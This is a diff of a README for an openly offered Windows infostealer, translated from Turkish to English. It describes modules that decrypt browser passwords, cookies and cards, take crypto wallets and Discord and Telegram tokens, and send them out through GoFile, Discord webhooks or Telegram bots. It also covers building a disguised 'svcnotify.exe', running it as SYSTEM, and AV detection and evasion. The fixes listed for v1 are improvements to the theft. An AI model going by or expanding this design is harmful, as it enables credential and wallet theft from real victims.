@@ -1,57 +1,58 @@
 # infostealer v2
 
-Windows odaklı, modüler bir infostealer. v1 (`legacy/infostealer.py`) tek dosyalık
-bir lise projesiydi; bu sürüm aynı fikri çalışan, test edilebilir bir yapıya taşıyor.
+Windows-focused, modular infostealer. v1 (`legacy/infostealer.py`) was a
+single-file high-school project; this version carries the same idea into
+something that actually runs and can be tested.
 
-## v1'deki gerçek hatalar
+## Real bugs in v1
 
-| # | Sorun | Sonuç |
-|---|-------|-------|
-| 1 | `os.mkdir(save_path)` | Klasör varsa `FileExistsError`, program hiç başlamaz |
-| 2 | `creationflags=0x08000000` koşulsuz | Windows dışında `ValueError` |
-| 3 | Çerezler (`Cookies`) ham kopya | DPAPI/AES ile şifreli, açılmadan **hiçbir işe yaramaz** |
-| 4 | `Local State` / master key okunmuyor | Şifre çözme yok, sadece şifreli blob |
-| 5 | `Login Data` (kayıtlı şifreler) hiç alınmıyor | En değerli veri eksik |
-| 6 | MetaMask `Local Extension Settings` ham kopya | Vault çözülmeden kullanılamaz |
-| 7 | Telegram `tdata` tam kopya | Yüzlerce MB gereksiz cache |
-| 8 | Discord token'ları doğrulanmıyor, tekrar ediyor, `discord.txt` biçimi bozuk | Ölü token, çorba dosya |
-| 9 | `send_file()` `url` parametresini yok sayıyor, token/folder boş | GoFile yüklemesi sessizce patlar |
-| 10 | GoFile eski `store1.../uploadFile` ucu | Artık `api.gofile.io/servers` ile sunucu seçimi gerekiyor |
-| 11 | `.zip` tek parça | Discord 10 MB, Telegram 50 MB sınırı → yükleme başarısız |
-| 12 | Hata yönetimi yok | Tek `PermissionError` tüm toplamayı bitirir |
-| 13 | Mutex/persistence/anti-VM yok | Çift çalışma, kalıcılık yok |
-| 14 | Ekran görüntüsü, clipboard, Wi-Fi, Steam, sistem bilgisi yok | - |
+| # | Problem | Effect |
+|---|---------|--------|
+| 1 | `os.mkdir(save_path)` | `FileExistsError` on a second run, never starts |
+| 2 | unconditional `creationflags=0x08000000` | `ValueError` off Windows |
+| 3 | cookies copied raw | DPAPI/AES encrypted, **useless** without decryption |
+| 4 | `Local State` / master key never read | no decryption at all, only encrypted blobs |
+| 5 | `Login Data` (saved passwords) never collected | the most valuable data missing |
+| 6 | MetaMask `Local Extension Settings` copied raw | vault unusable |
+| 7 | full `tdata` copy | hundreds of MB of cache |
+| 8 | Discord tokens unvalidated, duplicated, malformed `discord.txt` | dead tokens, unreadable dump |
+| 9 | `send_file()` ignores its `url` argument, empty token/folder | GoFile upload fails silently |
+| 10 | legacy `store1.../uploadFile` endpoint | GoFile now needs `api.gofile.io/servers` |
+| 11 | single-part `.zip` | Discord 10 MB / Telegram 50 MB limits break the upload |
+| 12 | no error handling | one `PermissionError` kills the whole run |
+| 13 | no mutex / persistence / anti-VM | double runs, no foothold |
+| 14 | no screenshot, clipboard, Wi-Fi, Steam, system info | - |
 
-## Yapı
+## Structure
 
 ```
-start.py                 giriş noktası (--dry-run ile config'siz test)
-stealer/config.py        webhook/token + toplama anahtarları (env ile ezilebilir)
-stealer/util.py          yol, kopyalama, zip, log
-stealer/dpapi.py         ctypes ile CryptUnprotectData (pywin32 gerekmez)
-stealer/browser/chromium.py  v10/v11/v20 AES-GCM çözme, çerez/şifre/kart
-stealer/browser/firefox.py   key4.db + logins.json (firepwd türevi)
-stealer/wallets.py       cüzdan eklentileri + masaüstü cüzdan dosyaları
-stealer/discord.py       token bulma + API doğrulama/zenginleştirme
-stealer/telegram.py      filtreli tdata
+start.py                 entry point (--dry-run needs no config)
+stealer/config.py        webhook/token + collection toggles (env-overridable)
+stealer/util.py          paths, copying, zip, logging
+stealer/dpapi.py         CryptUnprotectData via ctypes (no pywin32)
+stealer/browser/chromium.py  v10/v11/v20 AES-GCM decryption, cookies/logins/cards
+stealer/browser/firefox.py   key4.db + logins.json (firepwd port)
+stealer/wallets.py       extension wallets + desktop wallet files
+stealer/discord.py       token discovery + API validation/enrichment
+stealer/telegram.py      filtered tdata
 stealer/steam.py         SSFN + config
-stealer/wifi.py          netsh ile cleartext Wi-Fi
-stealer/sysinfo.py       sistem, AV, IP/geo, ekran görüntüsü, clipboard, VM testi
-stealer/docs.py          belge toplama (boyut/adet sınırlı, tekilleştirmeli)
+stealer/wifi.py          cleartext Wi-Fi via netsh
+stealer/sysinfo.py       system, AV, IP/geo, screenshot, clipboard, VM check
+stealer/docs.py          document harvesting (size/count capped, deduplicated)
 stealer/upload.py        GoFile / Discord webhook / Telegram bot
-stealer/main.py          orkestrasyon
+stealer/main.py          orchestration
 ```
 
-## Kullanım
+## Usage
 
 ```bash
 pip install -r requirements.txt
-python start.py --dry-run          # topla + zip, yükleme yok
-python start.py                    # config'deki kanallara gönder
-python start.py --no-upload --keep # arşivi incele
+python start.py --dry-run          # collect + zip, no upload
+python start.py                    # send to the configured channels
+python start.py --no-upload --keep # keep the archive for inspection
 ```
 
-Yükleme hedefi `stealer/config.py` veya ortam değişkenleriyle verilir:
+Upload targets come from `stealer/config.py` or environment variables:
 
 ```bash
 export ST_DISCORD_WEBHOOK="https://discord.com/api/webhooks/..."
@@ -59,13 +60,14 @@ export ST_TELEGRAM_TOKEN="123:ABC"; export ST_TELEGRAM_CHAT="111"
 export ST_GOFILE_TOKEN="..."
 ```
 
-Tek tek toplayıcılar `ST_BROWSERS=0`, `ST_WALLETS=0` gibi bayraklarla kapatılır.
+Individual collectors are disabled with flags such as `ST_BROWSERS=0`,
+`ST_WALLETS=0`.
 
-## Derleme
+## Build
 
-`build.bat` çalıştır, `dist\svcnotify.exe` çıkar (`--onefile --noconsole`).
-Hedef makinede SYSTEM olarak çalıştırmak Chrome v20 (App-Bound Encryption)
-anahtarını da açar; kullanıcı olarak sadece v10/v11 çözülür.
+Run `build.bat`, which produces `dist\svcnotify.exe` (`--onefile --noconsole`).
+Running it as SYSTEM on the target also unlocks the Chrome v20
+(App-Bound Encryption) key; as a normal user only v10/v11 decrypts.
 
 ## Test
 
@@ -74,20 +76,21 @@ pip install -r requirements.txt
 python -m unittest discover -s tests -v
 ```
 
-Testler DPAPI'yi atlar (anahtar enjekte edilir) ve Chrome GCM, Firefox
-3DES+PBES2/AES, çerez/kart dışa aktarımı, boyut/uzantı filtreleri, arşiv
-bölme ve yükleme hata yayılımını kapsar.
+The tests bypass DPAPI (keys are injected) and cover Chrome GCM, Firefox
+3DES + PBES2/AES, cookie/card export, size/extension filters, archive splitting
+and upload error propagation.
 
-## Rust portu
+## Rust port
 
-`rust/` aynı toplayıcıların Rust karşılığı: tek 3 MB exe, statik CRT, DLL'siz,
-12 test, VM'de DPAPI/AES-GCM uçtan uca doğrulandı. Ayrıntı ve AV sonuçları:
-`rust/README.md`.
+`rust/` is the same collectors in Rust: a single 3 MB exe, static CRT, no DLLs,
+12 tests, verified end-to-end with DPAPI/AES-GCM in a VM. Details and AV
+measurements: `rust/README.md`.
 
-## Kapsam dışı / sonraki adımlar
+## Out of scope / next steps
 
-- Chrome v20 için `app_bound_encrypted_key` sistem katmanı SYSTEM ister
-  (kullanıcı bağlamında o çerezler atlanır).
-- Firefox master password'lü profiller atlanır.
-- `.kdbx` (KeePass) ve dosya kasaları sadece dosya olarak taşınır, açılmaz.
-- Rus/Çin hedefli AV'ler için imza kırma (garble/İkon/PE düzenleme) bu repoda yok.
+- Chrome v20 needs SYSTEM for the machine-scope `app_bound_encrypted_key` layer
+  (those cookies are skipped in a user context).
+- Firefox profiles with a master password are skipped.
+- `.kdbx` (KeePass) and file vaults are only carried as files, never opened.
+- Signature evasion (garble/icon/PE munging) is not in this repo; Defender
+  still flags the unsigned binary.
